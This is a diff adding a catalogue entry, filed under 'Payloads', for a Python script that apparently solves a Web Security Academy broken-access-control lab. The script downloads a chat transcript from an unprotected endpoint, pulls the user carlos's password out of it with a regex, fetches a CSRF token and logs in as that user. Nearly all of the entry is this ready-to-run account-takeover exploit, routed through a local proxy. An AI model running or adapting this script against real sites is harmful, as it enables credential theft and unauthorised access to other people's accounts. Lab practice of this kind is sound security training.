@@ -1,0 +1,19 @@
+id: wsa/broken-access-control/lab-11/access-control-lab-11.py
+title: access-control-lab-11.py
+category: Payloads
+tool: null
+vuln_class: Broken Access Control
+tags:
+- wsa
+- broken-access-control
+- python
+source_repo: Web-Security-Academy-Series
+source_path: broken-access-control/lab-11/access-control-lab-11.py
+source_url: https://gitlab.com/LinuxUser255/Web-Security-Academy-Series/-/blob/main/broken-access-control/lab-11/access-control-lab-11.py
+source_license: GPL-3.0-or-later
+upstream_hash: 6f2aa4a5ae9f9aae362ddc23d34040700daefbe54338755453b1106d08eef7e1
+ingest_hash: aa336a7a0c0c3e12756637ff1a21334a1d45d7bddc5f1e265d29770f1f4dfa61
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: "# access-control-lab-11.py\n\n```python\n#!/usr/bin/env python3\n\nimport requests\nimport sys\nimport urllib3\nfrom bs4 import BeautifulSoup\nimport re \n\nurllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)\n\nproxies = {'http': 'http://127.0.0.1:8080', 'https': 'http://127.0.0.1:8080'}\n\ndef retrive_carlos_password(s, url):\n    chat_url = url + \"/download-transcript/1.txt\"\n    r = s.get(chat_url, verify=False, proxies=proxies)\n    res = r.text\n    if 'password' in res:\n        print(\"(+) Found Carlos's password...\")\n        carlos_password = re.findall(r'password is (.*)\\.', res)\n        return carlos_password[0]\n    else:\n        print(\"(-) Could not find Carlos's password.\")\n        sys.exit(-1)\n\ndef get_csrf_token(s, url):\n    r = s.get(url, verify=False, proxies=proxies)\n    soup = BeautifulSoup(r.text, 'html.parser')\n    csrf = soup.find(\"input\", {'name': 'csrf'})['value']\n    return csrf\n\ndef carlos_login(s, url, password):\n\n    # Get CSRF token from the login page\n    login_url = url + \"/login\"\n    csrf_token = get_csrf_token(s, login_url)\n\n    # Login as the carlos user\n    print(\"(+) Logging in as the Carlos user...\")\n    data_login = {\"username\": \"carlos\", \"password\": password, \"csrf\": csrf_token}\n    r = s.post(login_url, data=data_login, verify=False, proxies=proxies)\n    res = r.text\n    if \"Log out\" in res:\n        print(\"(+) Successfully logged in as the carlos user.\")\n    else:\n        print(\"(-) Could not login as the Carlos user.\")\n        sys.exit(-1)\n\ndef main():\n    if len(sys.argv) != 2:\n        print(\"(+) Usage: %s <url>\" % sys.argv[0])\n        print(\"(+) Example: %s www.example.com\" % sys.argv[0])\n        sys.exit(-1)\n    \n    s = requests.Session()\n    url = sys.argv[1]\n    carlos_password = retrive_carlos_password(s, url)\n\n    print(\"(+) Logging into Carlos's account...\")\n    carlos_login(s, url, carlos_password)\n\n\nif __name__ == \"__main__\":\n    main()\n```"
